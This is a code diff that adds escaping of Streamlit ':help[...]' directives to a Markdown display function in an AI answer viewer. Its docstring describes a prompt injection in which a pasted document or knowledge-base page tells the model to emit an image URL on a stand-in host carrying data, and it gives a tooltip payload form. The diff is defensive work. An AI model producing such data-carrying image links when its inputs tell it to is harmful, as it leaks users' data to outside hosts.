@@ -231,8 +231,21 @@ def escape_diagrams(text):
     return FENCE_LANGUAGE.sub(plain, text)
 
 
+# The colons, some maybe escaped already, of a help directive: `:help[text]`, `::help[text]` or
+# `:::help`. Of the directives Streamlit 1.67 shows, only :help[text] shows its text again as
+# Markdown, in the tooltip of its help icon, so an image escaped in the text is loaded when the
+# icon is hovered. The others are escaped too, in case a later Streamlit shows them that way.
+HELP = re.compile(r"(?<![\\:])(?:(?:\\*:)+(?=help\[)|(?:\\*:){3,}(?=help(?![A-Za-z0-9_-])))")
+COLON = re.compile(r"(?<!\\)((?:\\\\)*):")  # a colon after an even number of backslashes
+
+
+def escape_help(text):
+    r"""Escape the colons of each help directive, so `:help[` becomes `\:help[`."""
+    return HELP.sub(lambda colons: COLON.sub(r"\1\\:", colons.group()), text)
+
+
 def show_markdown(text):
-    """Show an answer, a cached answer or a KB chunk as Markdown, without loading its images.
+    r"""Show an answer, a cached answer or a KB chunk as Markdown, without loading its images.
 
     The browser fetches a Markdown image as soon as it is shown, so a pasted document or a KB
     page that tells the model to add `![](https://example.com/?d=...)` could send data to any
@@ -247,8 +260,13 @@ def show_markdown(text):
     before the language. A run of 3 or more backticks or tildes counts as a fence wherever it
     is on its line, so a line of code that looks like one (in a Markdown tutorial) shows the
     `_` too.
+
+    Streamlit shows `:help[text]` as a help icon whose tooltip shows the text as Markdown again,
+    with its escapes read, so `:help[!\[x\](...)]` loads the image when the icon is hovered.
+    Its colon is escaped (`\:help[`), as are the colons of `::help[` and `:::help`, so it is
+    shown as text, and code shows the backslash.
     """
-    st.markdown(escape_diagrams(escape_images(str(text))))
+    st.markdown(escape_help(escape_diagrams(escape_images(str(text)))))
 
 
 # ------------------------------------------------------------------ sidebar
